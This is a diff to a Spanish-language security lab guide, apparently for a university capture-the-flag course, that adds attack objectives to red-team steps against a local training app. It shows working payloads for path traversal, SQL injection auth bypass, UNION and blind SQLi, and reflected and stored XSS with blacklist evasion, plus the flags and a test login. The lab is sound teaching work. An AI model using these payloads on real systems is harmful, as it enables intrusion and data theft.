@@ -77,6 +77,8 @@ GET /api/files/download?filename=politica_seguridad.txt
 ```
 En `FileController.java`, el servidor resuelve `filename` sobre `storage/public/` pero solo valida que no salga de `storage/`, permitiendo escapar hacia `storage/confidential/`.
 
+- **Objetivo del ataque**: Manipular el parámetro `filename` con secuencias `../` para salir de `storage/public/`, leer el archivo confidencial `storage/confidential/flag.txt` y obtener la flag junto con las pistas internas de los siguientes módulos.
+
 ### Fase Red Team — Escape de directorio
 1. Usá secuencias relativas `../` para salir de `storage/public/` y leer `storage/confidential/flag.txt`:
    ```bash
@@ -113,6 +115,8 @@ SELECT id, username, role, email FROM users WHERE username = '<USUARIO>' AND pas
 *(Credencial de referencia válida para pruebas normales: `agomez` / `GomezPass#2026`)*.
 
 #### Fase Red Team — Auth Bypass
+- **Objetivo del ataque**: Iniciar sesión sin conocer ninguna contraseña válida alterando la lógica de la cláusula `WHERE` con una tautología booleana (`' OR '1'='1'--`).
+
 Inyectá un payload booleano que cierre la comilla y comente el resto de la consulta:
 ```bash
 curl -s -X POST http://localhost:8080/api/users/login \
@@ -124,13 +128,13 @@ curl -s -X POST http://localhost:8080/api/users/login \
 
 ### Parte 2 (Día 2): UNION-Based & Blind SQLi
 1. **Buscador del directorio (`GET /api/users/search?username=...`)**:
-   Permite extraer la tabla secundaria `audit_secrets` (4 columnas + 1 literal para empatar las 5 columnas de la consulta original):
+   - **Objetivo del ataque**: Exfiltrar registros de una tabla secundaria oculta (`audit_secrets`, con tokens internos y la flag) combinando resultados con `UNION SELECT` (4 columnas + 1 literal para empatar las 5 columnas de la consulta original):
    ```text
    ' UNION SELECT id, code_name, secret_value, classification, 'x' FROM audit_secrets--
    ```
    - **Flag UNION**: `FLAG{UNSL_SQLI_UNION_EXTRACTION_2026}`.
 2. **Verificador silencioso (`GET /api/users/check?username=...`)**:
-   Permite inferencia booleana (Blind SQLi) comparando respuestas verdaderas vs. falsas:
+   - **Objetivo del ataque**: Inferir información verdadera o falsa (por ejemplo, confirmar la existencia de usuarios o deducir datos carácter por carácter) observando únicamente la respuesta booleana (`exists: true/false`) cuando el endpoint no devuelve filas ni errores SQL:
    - Verdadero: `agomez' AND '1'='1`
    - Falso: `agomez' AND '1'='2`
 
@@ -241,13 +245,13 @@ Al probar nuevamente los payloads en la interfaz web, verás los avisos verdes d
 
 ### Fase Red Team — Reflected & Stored XSS
 1. **XSS Reflejado (`GET /api/profile/greet?name=...`)**:
-   El parámetro `name` se inserta sin escape en la respuesta HTML:
+   - **Objetivo del ataque**: Inyectar código JavaScript en el parámetro `name` para que se ejecute en el navegador al renderizar la respuesta HTML sin escape ni CSP, exponiendo el token de sesión simulado (`window.__SIU_DEMO_SESSION__`):
    ```bash
    curl -i "http://localhost:8080/api/profile/greet?name=%3Cimg%20src%3Dx%20onerror%3D%22alert(window.__SIU_DEMO_SESSION__)%22%3E"
    ```
    - **Flag Red Team**: `FLAG{UNSL_XSS_DOM_INJECTION_ALERT_2026}`.
 2. **XSS Almacenado (`POST /api/profile/notes` y `GET /api/profile/notes`)**:
-   Las observaciones del perfil aplican un filtro ingenuo de lista negra (`<script`, `<img` y `onerror` se reemplazan por `[filtrado]`), pero el contenido se sigue renderizando como HTML en el DOM sin escapar. Podés evadir el filtro usando otra etiqueta con manejador de eventos (por ejemplo `<svg onload=...>` o `<details open ontoggle=...>`); las notas quedan aisladas por sesión mediante la cabecera `X-Lab-Session` para no afectar a otros estudiantes:
+   - **Objetivo del ataque**: Evadir el filtro ingenuo de lista negra (`<script`, `<img` y `onerror` se reemplazan por `[filtrado]`) y persistir un payload HTML/JS válido (como `<svg onload=...>` o `<details open ontoggle=...>`) en la base de datos para que se ejecute automáticamente cada vez que se cargue el muro de observaciones. Las notas quedan aisladas por sesión mediante la cabecera `X-Lab-Session` para no afectar a otros estudiantes:
    ```bash
    curl -s -X POST "http://localhost:8080/api/profile/notes" \
      -H "Content-Type: application/json" \
